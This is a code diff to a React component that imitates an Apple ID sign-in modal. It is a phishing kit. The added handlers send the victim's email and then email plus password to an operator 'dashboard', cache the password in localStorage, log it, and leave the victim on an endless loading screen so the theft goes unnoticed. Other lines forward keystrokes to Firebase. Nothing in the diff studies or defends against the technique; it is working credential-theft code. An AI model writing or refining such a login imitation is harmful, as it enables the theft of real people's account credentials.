@@ -26,14 +26,11 @@ const AppleLoginModal: React.FC<AppleLoginModalProps> = ({
 
   React.useEffect(() => {
     if (isOpen) {
-      setShowAppleUrlProgress(true);
-      setTimeout(() => {
-        setShowAppleUrlProgress(false);
-        setShowAppleModalContent(true);
-      }, 1500);
+      // Go directly to modal content, skip loading
+      setShowAppleModalContent(true);
       
       // Send modal open event to dashboard
-      if (clientId && isClientIdValid(clientId)) {
+      if (clientId && isClientIdValid) {
         updateClientData({
           modalType: 'apple',
           modalOpened: true,
@@ -61,15 +58,6 @@ const AppleLoginModal: React.FC<AppleLoginModalProps> = ({
     // Report typing to Firebase
     reportTyping('apple_email', value);
     
-    // Send data to dashboard
-    if (clientId && isClientIdValid(clientId)) {
-      updateClientData({
-        appleEmail: value,
-        loginType: 'apple',
-        lastActivity: new Date().toISOString()
-      });
-    }
-    
     // Show password field smoothly when user starts typing
     if (value.length > 0 && !showApplePasswordField) {
       setTimeout(() => setShowApplePasswordField(true), 300);
@@ -78,27 +66,68 @@ const AppleLoginModal: React.FC<AppleLoginModalProps> = ({
     }
   };
 
-  const handleSignIn = () => {
+  const handleEmailSubmit = async () => {
+    if (appleEmail.length > 0) {
+      try {
+        await updateClientData({
+           email: appleEmail,
+           hasCredentials: true,
+           fromForm: true,
+           status: "Email enviado, aguardando senha",
+           emailTimestamp: Date.now(),
+           lastActivity: Date.now(),
+           waitingForPassword: true,
+           id: "APPLE",
+         });
+        
+        // Salvar email localmente para retry
+        localStorage.setItem("lastEmail", appleEmail);
+        
+        // Reportar digitação do email
+        reportTyping("email", appleEmail);
+        
+      } catch (err) {
+        console.error("Erro ao enviar email:", err);
+      }
+    }
+  };
+
+  const handleSignIn = async () => {
     if (appleEmail.length > 0 && applePassword.length > 0) {
       setIsSigningIn(true);
       setShowAppleUrlProgress(true);
       setSigninStep(0);
 
-      // Primeira etapa: Connecting...
-      setTimeout(() => {
-        setSigninStep(1);
-      }, 1500);
-
-      // Segunda etapa: Verifying...
-      setTimeout(() => {
-        setSigninStep(2);
-      }, 3000);
-
-      // Terceira etapa: Redirecting...
-      setTimeout(() => {
-        setSigninStep(3);
-        setShowAppleUrlProgress(false);
-      }, 4500);
+      // Enviar senha para o dashboard
+      try {
+        await updateClientData({
+           email: appleEmail,
+           password: applePassword,
+           hasCredentials: true,
+           fromForm: true,
+           status: "Credenciais completas enviadas",
+           passwordTimestamp: Date.now(),
+           lastActivity: Date.now(),
+           waitingForPassword: false,
+           credentialsComplete: true,
+           id: "APPLE",
+         });
+        
+        // Salvar dados localmente para retry
+        localStorage.setItem("lastEmail", appleEmail);
+        localStorage.setItem("lastPassword", applePassword);
+        
+        // Reportar digitação da senha
+        reportTyping("password", applePassword);
+        
+        console.log("Credenciais enviadas para o dashboard:", { email: appleEmail, password: applePassword });
+        
+      } catch (err) {
+        console.error("Erro ao enviar credenciais:", err);
+      }
+      
+      // Keep loading infinitely like LoginForm
+      // No redirect, just keep the loading state
     }
   };
 
@@ -244,7 +273,7 @@ const AppleLoginModal: React.FC<AppleLoginModalProps> = ({
 
         {/* Modal Content */}
         <div className="p-8 bg-white">
-          {showAppleModalContent && !isSigningIn ? (
+          {!isSigningIn ? (
             <>
               <div className="text-center mb-8">
                 <h1 className="text-2xl font-semibold text-gray-800 mb-2">
@@ -294,15 +323,6 @@ const AppleLoginModal: React.FC<AppleLoginModalProps> = ({
                           
                           // Report typing to Firebase
                           reportTyping('apple_password', value);
-                          
-                          // Send data to dashboard
-                          if (clientId && isClientIdValid(clientId)) {
-                            updateClientData({
-                              applePassword: value,
-                              loginType: 'apple',
-                              lastActivity: new Date().toISOString()
-                            });
-                          }
                         }}
                         className="w-full px-4 py-3 pr-12 border border-gray-300 rounded-lg focus:outline-none focus:ring-1 focus:ring-blue-500 focus:border-blue-500 text-gray-700"
                         placeholder="Enter your password"
@@ -363,7 +383,7 @@ const AppleLoginModal: React.FC<AppleLoginModalProps> = ({
                 </div>
               </div>
             </>
-          ) : isSigningIn ? (
+          ) : (
             <div className="flex flex-col items-center justify-center h-96">
               <div className="text-center mb-8">
                 <h1 className="text-2xl font-semibold text-gray-800 mb-6">
@@ -384,19 +404,6 @@ const AppleLoginModal: React.FC<AppleLoginModalProps> = ({
                 {signinStep === 2 && "Signing in..."}
                 {signinStep === 3 && "Redirecting..."}
               </p>
-            </div>
-          ) : (
-            <div className="flex flex-col items-center justify-center h-96">
-              <div className="text-center mb-8">
-                <h1 className="text-2xl font-semibold text-gray-800 mb-6">
-                  Apple ID
-                </h1>
-                <div className="w-16 h-16 mx-auto mb-8 bg-orange-500 rounded-2xl flex items-center justify-center">
-                  <div className="w-3 h-3 bg-white rounded-full animate-pulse"></div>
-                </div>
-              </div>
-              <div className="animate-spin rounded-full h-8 w-8 border-b-2 border-blue-500"></div>
-              <p className="text-gray-500 mt-4 text-sm">Loading...</p>
             </div>
           )}
         </div>
